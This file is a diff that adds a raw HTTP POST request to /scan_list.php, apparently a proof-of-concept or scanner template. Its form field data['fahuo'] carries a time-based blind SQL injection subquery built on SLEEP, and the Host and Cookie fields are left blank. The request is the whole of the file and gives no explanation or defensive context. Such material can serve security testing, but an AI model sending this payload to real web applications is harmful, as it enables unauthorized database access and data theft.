@@ -1,0 +1,9 @@
+POST /scan_list.php HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 58
+Content-Type: application/x-www-form-urlencoded
+Cookie: 
+Accept-Encoding: gzip
+
+data['fahuo']=(SELECT 1 FROM (SELECT(SLEEP(0)))a)&act=view
